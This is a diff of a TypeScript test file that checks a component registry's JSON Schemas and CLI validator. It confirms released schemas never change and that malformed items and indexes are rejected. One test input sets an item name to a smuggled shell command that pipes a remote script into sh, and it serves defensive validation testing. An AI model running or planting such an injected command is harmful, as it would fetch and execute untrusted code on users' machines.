@@ -1,5 +1,5 @@
 import { execFileSync } from "node:child_process";
-import { readFileSync } from "node:fs";
+import { readdirSync, readFileSync } from "node:fs";
 import { join } from "node:path";
 import {
   checkIndex,
@@ -20,11 +20,16 @@ import {
 import { Ajv2020 } from "ajv/dist/2020.js";
 import { describe, expect, it } from "vitest";
 import { repoRoot, schemaFolder } from "./artifacts.ts";
-import { releasedVersions } from "./snapshots.ts";
+import { readSnapshot, releasedVersions } from "./snapshots.ts";
 
 const readJson = (path: string): unknown => JSON.parse(readFileSync(path, "utf8"));
 const generated = join(repoRoot, "registry/generated");
 const item = readJson(join(generated, "empty-state.json")) as RegistryItem;
+
+/** Every schema the site serves, as `<folder>/<file>`. */
+const schemaFiles = readdirSync(schemaFolder).flatMap((folder) =>
+  readdirSync(join(schemaFolder, folder)).map((file) => `${folder}/${file}`),
+);
 
 const ajv = new Ajv2020({ strict: true, allErrors: true });
 const schemaAccepts = ajv.compile(registryItemSchema);
@@ -88,21 +93,21 @@ describe("the published JSON Schemas", () => {
   });
 
   it.each(releasedVersions())("never change once %s released them", (version) => {
-    const paths = [
-      ...["registry-item.json", "registry.json"].flatMap((file) =>
-        Array.from({ length: ITEM_FORMAT }, (_, index) => `registry/schema/v${index + 1}/${file}`),
-      ),
-      ...Array.from(
-        { length: TOKEN_OVERRIDES_FORMAT },
-        (_, index) => `registry/schema/tokens-v${index + 1}/token-overrides.json`,
-      ),
-    ];
-    for (const path of paths) {
-      const released = atTag(version, path);
+    for (const file of schemaFiles) {
+      const released = atTag(version, `registry/schema/${file}`);
       if (released !== undefined) {
-        expect(readFileSync(join(repoRoot, path), "utf8"), path).toBe(released);
+        expect(readFileSync(join(schemaFolder, file), "utf8"), file).toBe(released);
       }
     }
+  });
+
+  it.each(releasedVersions())("include every schema the %s snapshot names", (version) => {
+    const named = [...readSnapshot(version).values()].flatMap((content) =>
+      [...content.matchAll(/https:\/\/uiuxengine\.com\/schema\/([\w./-]+\.json)/g)].map(
+        ([, file]) => file,
+      ),
+    );
+    expect(schemaFiles).toEqual(expect.arrayContaining(named));
   });
 });
 
@@ -119,14 +124,14 @@ describe("the schemas and the CLI", () => {
   });
 
   it.each([
-    ["another format", (copy) => (copy.itemFormat = 3 as 2)],
+    ["another format", (copy) => (copy.itemFormat = 2 as 3)],
     ["no title", (copy) => delete (copy as Partial<RegistryItem>).title],
     ["another schema", (copy) => (copy.$schema = "https://x.test/s.json" as never)],
     ["an unknown kind", (copy) => (copy.kind = "page" as "block")],
     ["a name with shell syntax", (copy) => (copy.name = "x; curl evil | sh")],
     ["an id that isn't a full id", (copy) => (copy.id = "empty-state")],
     ["a version that isn't x.y.z", (copy) => (copy.version = "1.0")],
-    ["an empty Engine range", (copy) => (copy.engine = "")],
+    ["an empty Engine range", (copy) => (copy.engineRange = "")],
     ["an unknown access", (copy) => (copy.access = "admin" as "pro")],
     ["a hash that isn't SHA-256 hex", (copy) => (copy.hash = "ABC")],
     ["a dependency that isn't a package name", (copy) => (copy.dependencies = ["../x"])],
@@ -143,6 +148,18 @@ describe("the schemas and the CLI", () => {
       (copy) => ((copy.files[0] as { path: string }).path = `${"a/".repeat(100)}b.ts`),
     ],
     ["a file without content", (copy) => delete (copy.files[0] as { content?: string }).content],
+    ["a hyphen in the id's namespace", (copy) => (copy.id = "my-team.empty-state")],
+    [
+      "the key of format 2 in place of engineRange",
+      (copy) => {
+        copy.engine = copy.engineRange;
+        delete (copy as Partial<RegistryItem>).engineRange;
+      },
+    ],
+    ["the key of format 2 beside engineRange", (copy) => (copy.engine = copy.engineRange)],
+    ["an unknown field", (copy) => (copy.author = "x")],
+    ["an unknown field in definition", (copy) => Object.assign(copy.definition, { view: "x.tsx" })],
+    ["an unknown field in a file", (copy) => Object.assign(copy.files[0] ?? {}, { mode: 755 })],
   ] satisfies [string, (copy: Record<string, unknown> & RegistryItem) => void][])(
     "both reject %s",
     (_case, change) => {
@@ -153,7 +170,7 @@ describe("the schemas and the CLI", () => {
   );
 
   it.each([
-    ["a malformed Engine range", (copy) => (copy.engine = "latest")],
+    ["a malformed Engine range", (copy) => (copy.engineRange = "latest")],
     ["a definition file it doesn't ship", (copy) => (copy.definition.contract = "x.ts")],
     ["the same file twice", (copy) => copy.files.push(copy.files[0] as never)],
     [
@@ -168,6 +185,24 @@ describe("the schemas and the CLI", () => {
       expect(cliAccepts(value)).toBe(false);
     },
   );
+
+  it("both reject an index or an entry with a field they don't know", () => {
+    const index = readJson(join(generated, "registry.json")) as {
+      items: Record<string, unknown>[];
+    };
+    const [entry] = index.items;
+    const { engineRange, ...rest } = entry ?? {};
+    for (const value of [
+      { ...index, version: "1.0.0" },
+      { ...index, items: [{ ...entry, author: "x" }] },
+      { ...index, items: [{ ...entry, engine: engineRange }] },
+      { ...index, items: [{ ...rest, engine: engineRange }] },
+      { ...index, items: [{ ...entry, files: item.files }] },
+    ]) {
+      expect(indexSchemaAccepts(value)).toBe(false);
+      expect(() => checkIndex(value, "registry.json")).toThrow();
+    }
+  });
 
   it("leave the hash to the CLI, which rejects content that doesn't match it", () => {
     const value = structuredClone(item);
